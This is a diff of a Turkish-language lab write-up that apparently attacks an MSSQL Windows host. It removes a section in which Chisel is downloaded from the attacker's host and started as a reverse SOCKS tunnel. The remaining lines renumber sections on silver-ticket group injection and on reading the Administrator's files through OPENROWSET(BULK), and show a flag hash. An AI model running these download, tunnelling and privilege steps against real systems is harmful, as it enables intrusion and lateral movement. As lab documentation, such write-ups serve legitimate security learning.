@@ -944,67 +944,7 @@ Access is denied.
 
 ---
 
-### 5.18 Bulgu #13 — Chisel ile SOCKS Pivot (Yalnızca 1433 Açıkken İç Ağa Erişim)
-
-Bu ortamda dışarıya yalnızca `1433` açık olduğundan (§5.1), daha ileri impacket araçlarının (ör. farklı bir SPN için bilet alma, SMB tabanlı işlemler) dahili portlara ulaşabilmesi için elde ettiğimiz OS kabuğu üzerinden bir **ters SOCKS tüneli** kuruldu.
-
-**Adım 1 — Chisel'i hedefe indir:**
-
-```powershell
-Invoke-WebRequest -Uri http://10.10.14.24/chisel_win64.exe -OutFile C:\Windows\Temp\chisel.exe
-```
-
-```powershell
-whoami
-dir
-```
-```text
-signed\mssqlsvc
-```
-
-```powershell
-pwd
-```
-```text
-Path
-----
-C:\Windows\Temp
-```
-
-**Adım 2 — Hedefte Chisel istemcisini, Kali'deki sunucuya ters bağlanacak ve bir SOCKS proxy açacak şekilde başlat:**
-
-```powershell
-Start-Process -FilePath C:\Windows\Temp\chisel.exe -ArgumentList "client 10.10.14.24:8080 R:socks" -NoNewWindow
-```
-
-**Adım 3 — Kali tarafında dosyayı servis et ve Chisel sunucusunu başlat:**
-
-```bash
-python3 -m http.server 80
-```
-```text
-Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
-10.129.145.245 - - [09/Dec/2026 12:19:27] "GET /chisel_win64.exe HTTP/1.1" 200 -
-10.129.145.245 - - [09/Dec/2026 12:21:54] "GET /chisel_win64.exe HTTP/1.1" 200 -
-```
-
-```bash
-./chisel server --reverse --port 8080
-```
-```text
-2026/12/09 12:22:38 server: Reverse tunnelling enabled
-2026/12/09 12:22:38 server: Fingerprint qag4vMe0/NA3KHk01vVEIBK3shkW49kRIs2llTdD+Ao=
-2026/12/09 12:22:38 server: Listening on http://0.0.0.0:8080
-2026/12/09 12:22:49 server: session#1: Client version (1.12.0-rc3) differs from server version (1.12.0~rc2-0kali1)
-2026/12/09 12:22:49 server: session#1: Open (user=- addr=10.129.145.245:62956 remotes=R:127.0.0.1:1080:socks)
-2026/12/09 12:22:49 server: session#1: tun: proxy#R:127.0.0.1:1080=>socks: Listening
-```
-
-**Etki:** Kali'de `127.0.0.1:1080` üzerinde bir SOCKS5 proxy açıldı; bu tünel üzerinden `proxychains` ile hedefin **yalnızca içeriden erişilebilir olan** herhangi bir portuna (ve gerekirse MSSQL'in kendisine de farklı bir yoldan) ulaşmak artık mümkün.
-
----
-
-### 5.19 İkinci Silver Ticket — Domain Admins + IT Gruplarının Birlikte Enjeksiyonu
+### 5.18 İkinci Silver Ticket — Domain Admins + IT Gruplarının Birlikte Enjeksiyonu
 
 `xp_cmdshell`'in OS seviyesinde yetersiz kaldığı kanıtlandığına göre (§5.17), bu sefer MSSQL oturumunun PAC'ine hem **`Domain Admins` (RID 512)** hem **`IT` (RID 1105)** birlikte enjekte edilerek daha kapsamlı bir SQL-seviyesi yetki denendi; kullanıcı adı bu noktada önemsiz çünkü yetki tamamen RID/gruplardan geliyor:
 
@@ -1065,7 +1005,7 @@ b'3486b3261b0ead2d9660ccb0c8d91b08\r\n'
 
 ---
 
-### 5.20 Bulgu #14 — OPENROWSET(BULK) ile xp_cmdshell'in Erişemediği Dosyayı Okuma
+### 5.19 Bulgu #14 — OPENROWSET(BULK) ile xp_cmdshell'in Erişemediği Dosyayı Okuma
 
 **`OPENROWSET(BULK ...)`** MSSQL'in yerleşik, dosya içeriğini düz veri olarak okumak için tasarlanmış bir fonksiyonu (`BULK` → dosyayı ham oku, `SINGLE_CLOB` → tek bir metin bloğu olarak döndür). Burada bir **güvenlik zafiyeti** olarak kullanıldı: dosya, `Administrator`'ın masaüstünden **hiçbir ek işletim sistemi süreci başlatmadan**, doğrudan SQL Server motorunun kendi belleği içinden okundu.
 
@@ -1073,7 +1013,7 @@ b'3486b3261b0ead2d9660ccb0c8d91b08\r\n'
 
 ---
 
-### 5.21 Root Flag
+### 5.20 Root Flag
 
 ```text
 b'3486b3261b0ead2d9660ccb0c8d91b08\r\n'
